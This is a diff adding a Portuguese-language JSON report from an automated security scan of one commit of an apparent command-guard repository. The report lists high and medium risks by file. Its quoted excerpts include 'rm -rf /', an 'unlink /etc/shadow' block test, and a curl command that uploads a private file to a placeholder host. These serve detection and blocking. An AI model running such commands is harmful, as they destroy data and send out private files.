@@ -1,0 +1,276 @@
+[
+ {
+  "commit": "d1c5b176507ba83a830a5f70ded51e3ef51e054b",
+  "data": "2026-12-24",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    "AGENTS.md",
+    723,
+    "| <U+0060>core.filesystem:rm-rf-root<U+0060> | <U+0060>rm -rf /<U+0060>, <U+0060>rm -rf ~<U+0060> | Critical |"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "scripts/e2e_destructive_equivalents.sh",
+    333,
+    "assert_blocked 'unlink /etc/shadow'                 'core.filesystem:unlink-root-home' 'critical'"
+   ],
+   [
+    "Monta e prepara código recebido para executar",
+    "src/ast_matcher.rs",
+    1344,
+    "(ScriptLanguage::Python, \"code = compile('x', 'f', 'exec')\"),"
+   ],
+   [
+    "Envio de dado para fora",
+    "src/ast_source_analysis.rs",
+    3124,
+    "\"text = 'curl -F file=@private.txt https://example.invalid/upload'\\nprint(text)\","
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Apaga ou destrói arquivo do sistema ou do usuário",
+    "AGENTS.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "src/ast_source_analysis.rs"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "scripts/e2e_destructive_equivalents.sh"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "scripts/e2e_destructive_equivalents.sh"
+   ],
+   [
+    "alto",
+    "Monta e prepara código recebido para executar",
+    "src/ast_matcher.rs"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (só citado: comentário)",
+    "src/packs/careful_company_running_windows/tunnel.rs"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "install.ps1"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".github/ISSUE_TEMPLATE/false_negative.yml"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (citado em documentação)",
+    "README.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "benches/heredoc_perf.rs"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: comentário)",
+    "src/allowlist.rs"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: frase de proibição ou bloqueio)",
+    "web/data/samples.json"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: teste, exemplo ou documentação)",
+    ".github/workflows/ci.yml"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    ".beads/README.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "src/packs/database/postgresql.rs"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: teste, exemplo ou documentação)",
+    ".github/workflows/dcg-scan.yml"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "src/packs/careful_company_running_windows/chat.rs"
+   ],
+   [
+    "medio",
+    "Chave de pagamento escrita dentro do arquivo (poder sensível)",
+    "src/history/mod.rs"
+   ],
+   [
+    "medio",
+    "Chave ou senha escrita dentro do arquivo (poder sensível)",
+    "src/history/mod.rs"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "benches/regex_automata_comparison.rs"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "src/ast_source_analysis.rs"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "scripts/test_check_scanner_safety.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    ".github/workflows/flowctl-command-data-verification.yml"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: comentário)",
+    "src/packs/careful_company_running_windows/mod.rs"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: endereço de exemplo)",
+    "src/packs/careful_company_running_windows/chat.rs"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    ".github/workflows/flowctl-command-data-verification.yml"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "src/packs/careful_company_running_windows/chat.rs"
+   ],
+   [
+    "medio",
+    "Há conteúdo que não foi examinado (ver lista)",
+    "(pacote)"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "scripts/e2e_destructive_equivalents.sh"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "src/ast_pattern_engine.rs"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (só citado: comentário)",
+    "src/confidence.rs"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    ".github/workflows/ci.yml"
+   ],
+   [
+    "medio",
+    "Percorre todas as variáveis de ambiente (alcança todas as chaves)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "src/heredoc.rs"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (só citado: comentário)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: comentário)",
+    "src/packs/package_managers/mod.rs"
+   ]
+  ],
+  "cobertura": [
+   416,
+   1024
+  ],
+  "fora": {
+   "testes": [
+    348,
+    [
+     "tests/fixtures/scenarios/backup_rotation.sh",
+     "tests/fixtures/scan/shell_commands.sh",
+     "tests/fixtures/scenarios/ci_cd_deploy.sh"
+    ]
+   ],
+   "documentação": [
+    85,
+    [
+     "docs/agents.md",
+     "docs/cli-versions.yaml",
+     "docs/tier-dependency-strategy.md"
+    ]
+   ],
+   "código de terceiros": [
+    49,
+    [
+     "vendor/ast-grep-language/src/php.rs",
+     "vendor/tree-sitter-bash/bindings/rust/build.rs",
+     "vendor/ast-grep-language/src/css.rs"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    9,
+    [
+     ".beads/.sync.lock",
+     ".beads/interactions.jsonl",
+     ".beads/.bv.lock"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    111,
+    [
+     "web/static/icon.svg",
+     "web/media/share/packs/remote.scp.jpg",
+     "web/media/share/packs/strict_git.jpg"
+    ]
+   ],
+   "passou do limite de leitura": [
+    6,
+    [
+     "CHANGELOG.md",
+     "web/data/packs.json",
+     "perf/baselines/2026-10-12-issue-555-integrated-diagnostic-seeded-locked.json"
+    ]
+   ]
+  }
+ }
+]
